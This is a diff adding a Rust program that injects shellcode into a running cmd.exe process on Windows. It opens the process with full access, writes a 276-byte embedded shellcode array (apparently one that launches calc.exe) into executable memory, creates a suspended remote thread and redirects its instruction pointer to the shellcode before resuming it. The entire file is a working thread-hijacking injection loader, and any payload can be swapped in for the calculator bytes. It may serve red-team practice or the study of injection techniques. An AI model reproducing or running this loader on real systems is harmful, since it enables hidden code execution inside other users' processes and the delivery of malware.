@@ -1,0 +1,134 @@
+use std::os::raw::c_void;
+
+use windows::Win32::{
+    Foundation::{CloseHandle, WAIT_OBJECT_0}, System::{
+        Diagnostics::{Debug::{CONTEXT, CONTEXT_FULL_AMD64, GetThreadContext, SetThreadContext, WriteProcessMemory}, ToolHelp::{CreateToolhelp32Snapshot, PROCESSENTRY32, Process32First, Process32Next, TH32CS_SNAPPROCESS}}, LibraryLoader::{GetProcAddress, LoadLibraryA}, Memory::{MEM_COMMIT, MEM_RESERVE, PAGE_EXECUTE_READWRITE, VirtualAllocEx}, Threading::{
+            CREATE_SUSPENDED, CreateRemoteThread, GetExitCodeThread, INFINITE, OpenProcess, PROCESS_ALL_ACCESS, ResumeThread, WaitForSingleObject,
+        },
+    },
+};
+use windows_core::s;
+
+const CALC: [u8; 276] = [
+    0xfc, 0x48, 0x83, 0xe4, 0xf0, 0xe8, 0xc0, 0x00, 0x00, 0x00, 0x41, 0x51, 0x41, 0x50,
+    0x52, 0x51, 0x56, 0x48, 0x31, 0xd2, 0x65, 0x48, 0x8b, 0x52, 0x60, 0x48, 0x8b, 0x52,
+    0x18, 0x48, 0x8b, 0x52, 0x20, 0x48, 0x8b, 0x72, 0x50, 0x48, 0x0f, 0xb7, 0x4a, 0x4a,
+    0x4d, 0x31, 0xc9, 0x48, 0x31, 0xc0, 0xac, 0x3c, 0x61, 0x7c, 0x02, 0x2c, 0x20, 0x41,
+    0xc1, 0xc9, 0x0d, 0x41, 0x01, 0xc1, 0xe2, 0xed, 0x52, 0x41, 0x51, 0x48, 0x8b, 0x52,
+    0x20, 0x8b, 0x42, 0x3c, 0x48, 0x01, 0xd0, 0x8b, 0x80, 0x88, 0x00, 0x00, 0x00, 0x48,
+    0x85, 0xc0, 0x74, 0x67, 0x48, 0x01, 0xd0, 0x50, 0x8b, 0x48, 0x18, 0x44, 0x8b, 0x40,
+    0x20, 0x49, 0x01, 0xd0, 0xe3, 0x56, 0x48, 0xff, 0xc9, 0x41, 0x8b, 0x34, 0x88, 0x48,
+    0x01, 0xd6, 0x4d, 0x31, 0xc9, 0x48, 0x31, 0xc0, 0xac, 0x41, 0xc1, 0xc9, 0x0d, 0x41,
+    0x01, 0xc1, 0x38, 0xe0, 0x75, 0xf1, 0x4c, 0x03, 0x4c, 0x24, 0x08, 0x45, 0x39, 0xd1,
+    0x75, 0xd8, 0x58, 0x44, 0x8b, 0x40, 0x24, 0x49, 0x01, 0xd0, 0x66, 0x41, 0x8b, 0x0c,
+    0x48, 0x44, 0x8b, 0x40, 0x1c, 0x49, 0x01, 0xd0, 0x41, 0x8b, 0x04, 0x88, 0x48, 0x01,
+    0xd0, 0x41, 0x58, 0x41, 0x58, 0x5e, 0x59, 0x5a, 0x41, 0x58, 0x41, 0x59, 0x41, 0x5a,
+    0x48, 0x83, 0xec, 0x20, 0x41, 0x52, 0xff, 0xe0, 0x58, 0x41, 0x59, 0x5a, 0x48, 0x8b,
+    0x12, 0xe9, 0x57, 0xff, 0xff, 0xff, 0x5d, 0x48, 0xba, 0x01, 0x00, 0x00, 0x00, 0x00,
+    0x00, 0x00, 0x00, 0x48, 0x8d, 0x8d, 0x01, 0x01, 0x00, 0x00, 0x41, 0xba, 0x31, 0x8b,
+    0x6f, 0x87, 0xff, 0xd5, 0xbb, 0xe0, 0x1d, 0x2a, 0x0a, 0x41, 0xba, 0xa6, 0x95, 0xbd,
+    0x9d, 0xff, 0xd5, 0x48, 0x83, 0xc4, 0x28, 0x3c, 0x06, 0x7c, 0x0a, 0x80, 0xfb, 0xe0,
+    0x75, 0x05, 0xbb, 0x47, 0x13, 0x72, 0x6f, 0x6a, 0x00, 0x59, 0x41, 0x89, 0xda, 0xff,
+    0xd5, 0x63, 0x61, 0x6c, 0x63, 0x2e, 0x65, 0x78, 0x65, 0x00
+];
+
+fn main() -> anyhow::Result<()> {
+    let mut pid = 0;
+
+    let snapshot = unsafe { CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0) }
+        .expect("Failed to obtain snapshot handle.");
+
+    let mut entry = PROCESSENTRY32::default();
+    entry.dwSize = size_of::<PROCESSENTRY32>() as u32;
+
+    let _ = unsafe { Process32First(snapshot, &mut entry) }
+        .expect("Failed to obtain first process");
+
+    loop {
+        let filename = String::from_utf8(entry.szExeFile
+            .iter()
+            .take_while(|i| **i != 0)
+            .map(|i| *i as u8)
+            .collect::<Vec<u8>>()
+        )
+            .expect("Invalid process name.");
+
+        if filename.eq_ignore_ascii_case("cmd.exe") {
+           pid = entry.th32ProcessID; 
+           break;
+        }
+        let _ = unsafe { Process32Next(snapshot, &mut entry) }
+            .expect("Failed to obtain next process.");
+    }
+
+    println!("Injection pid: {pid:x}");
+    let phandle = unsafe { OpenProcess(PROCESS_ALL_ACCESS, false, pid) }
+        .expect(&format!("Failed to open process. process id: 0x{pid:x}"));
+
+    let remote_buf = unsafe {
+        VirtualAllocEx(
+            phandle,
+            None,
+            size_of_val(&CALC),
+            MEM_RESERVE | MEM_COMMIT,
+            PAGE_EXECUTE_READWRITE,
+        )
+    };
+    println!("remote buffer: 0x{remote_buf:?}");
+
+    let _ = unsafe {
+        WriteProcessMemory(
+            phandle,
+            remote_buf,
+            CALC.as_ptr() as *const c_void,
+            size_of_val(&CALC),
+            None,
+        )
+    }
+    .expect("Failed to write buffer to remote process");
+
+    let module = unsafe { LoadLibraryA(s!("kernelbase.dll")) }
+        .expect("Failed to load kernel32.dll");
+
+    let p = unsafe { GetProcAddress(module, s!("LoadLibraryA")) }
+        .expect("Failed to get LoadLibraryA address.");
+
+    let mut tid = 0;
+    let remote_thread = unsafe {
+        CreateRemoteThread(
+            phandle,
+            None,
+            0,
+            Some(std::mem::transmute(p)),
+            //Some(load_library),
+            None,
+            CREATE_SUSPENDED.0,
+            Some(&mut tid),
+        )
+    }
+    .expect("Failed to create remote thread");
+
+    println!("tid: {tid}");
+
+    let mut ctx = CONTEXT::default();
+    ctx.ContextFlags = CONTEXT_FULL_AMD64;
+    let _ = unsafe { GetThreadContext(remote_thread, &mut ctx) }
+        .expect("Failed to get thread context");
+
+    ctx.Rip = remote_buf as usize as u64;
+    println!("ctx.rip: 0x{:x}", remote_buf as usize as u64);
+    let _ = unsafe { SetThreadContext(remote_thread, &ctx) }
+        .expect("Failed to set thread context");
+
+    let _ = unsafe { ResumeThread(remote_thread) };
+
+    let wait_event = unsafe { WaitForSingleObject(remote_thread, INFINITE) };
+    if wait_event == WAIT_OBJECT_0 {
+        let mut exit_code = 0_u32;
+        let _ = unsafe { GetExitCodeThread(remote_thread, &mut exit_code) };
+    }
+    let _ = unsafe { CloseHandle(remote_thread) };
+    let _ = unsafe { CloseHandle(phandle) };
+
+    Ok(())
+}
